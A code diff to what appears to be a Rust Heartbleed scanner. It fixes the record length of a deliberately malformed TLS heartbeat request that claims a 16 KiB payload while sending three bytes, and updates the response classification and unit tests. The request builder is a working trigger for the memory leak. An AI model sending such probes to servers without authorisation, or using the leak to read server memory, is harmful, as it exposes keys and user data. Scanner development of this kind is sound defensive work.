@@ -3,7 +3,11 @@ use crate::Result;
 use crate::constants::{CONTENT_TYPE_HEARTBEAT, HEARTBEAT_REQUEST};
 
 const CLAIMED_PAYLOAD_LEN: u16 = 0x4000;
-const CLAIMED_RECORD_BODY_LEN: u16 = CLAIMED_PAYLOAD_LEN + 3;
+/// The record holds only the type byte and the payload-length claim: the lie
+/// is in the heartbeat's payload_length, never in the record length. A record
+/// length covering the claimed payload makes the server wait for 16 KiB that
+/// never arrive, so even a vulnerable server would never answer.
+const REQUEST_RECORD_BODY_LEN: u16 = 3;
 const MIN_SUSPICIOUS_RESPONSE: usize = 16;
 const WARNING_THRESHOLD: usize = 32;
 
@@ -15,7 +19,7 @@ pub(super) const BYTES_SENT: usize = 8;
 /// servers untested.
 pub(super) fn malicious_request(record_version: u16) -> Result<Vec<u8>> {
     let version = record_version.to_be_bytes();
-    let heartbeat_msg_len = CLAIMED_RECORD_BODY_LEN.to_be_bytes();
+    let heartbeat_msg_len = REQUEST_RECORD_BODY_LEN.to_be_bytes();
 
     Ok(vec![
         CONTENT_TYPE_HEARTBEAT,
@@ -49,13 +53,13 @@ fn details(bytes_received: usize, valid_heartbeat_response: bool, vulnerable: bo
             return format!(
                 "VULNERABLE: Heartbleed detected. Received {} bytes (sent {} bytes, claimed {} bytes in heartbeat). \
                  NOTE: Response size is small, manual verification recommended.",
-                bytes_received, BYTES_SENT, CLAIMED_RECORD_BODY_LEN
+                bytes_received, BYTES_SENT, CLAIMED_PAYLOAD_LEN
             );
         }
 
         return format!(
             "VULNERABLE: Heartbleed detected. Received {} bytes (sent {} bytes, claimed {} bytes). Memory leak confirmed.",
-            bytes_received, BYTES_SENT, CLAIMED_RECORD_BODY_LEN
+            bytes_received, BYTES_SENT, CLAIMED_PAYLOAD_LEN
         );
     }
 
@@ -76,7 +80,7 @@ fn details(bytes_received: usize, valid_heartbeat_response: bool, vulnerable: bo
 
     format!(
         "Not vulnerable - Received {} bytes (sent {} bytes, claimed {} bytes, threshold: {})",
-        bytes_received, BYTES_SENT, CLAIMED_RECORD_BODY_LEN, MIN_SUSPICIOUS_RESPONSE
+        bytes_received, BYTES_SENT, CLAIMED_PAYLOAD_LEN, MIN_SUSPICIOUS_RESPONSE
     )
 }
 
@@ -84,6 +88,7 @@ fn details(bytes_received: usize, valid_heartbeat_response: bool, vulnerable: bo
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::constants::TLS_RECORD_HEADER_SIZE;
 
     #[test]
     fn malicious_request_uses_oversized_payload_claim() {
@@ -92,10 +97,10 @@ mod tests {
         assert_eq!(request.len(), BYTES_SENT);
         assert_eq!(&request[1..3], &[0x03, 0x01]);
         assert_eq!(request[0], CONTENT_TYPE_HEARTBEAT);
-        assert_eq!(
-            u16::from_be_bytes([request[3], request[4]]),
-            CLAIMED_RECORD_BODY_LEN
-        );
+        // The record length is honest (type + payload_length only); the
+        // oversized claim lives in the heartbeat payload_length.
+        assert_eq!(u16::from_be_bytes([request[3], request[4]]), 3);
+        assert_eq!(request.len(), TLS_RECORD_HEADER_SIZE + 3);
         assert_eq!(
             u16::from_be_bytes([request[6], request[7]]),
             CLAIMED_PAYLOAD_LEN
@@ -128,7 +133,7 @@ mod tests {
 
     #[test]
     fn valid_short_heartbeat_response_does_not_meet_suspicious_threshold() {
-        let response = [0x18, 0x03, 0x03, 0x00, 0x03, 0x02, 0x00, 0x00];
+        let response = [0x18, 0x03, 0x03, 0x00, 0x04, 0x02, 0x00, 0x01, 0xaa];
 
         let result = classify_response(&response);
 
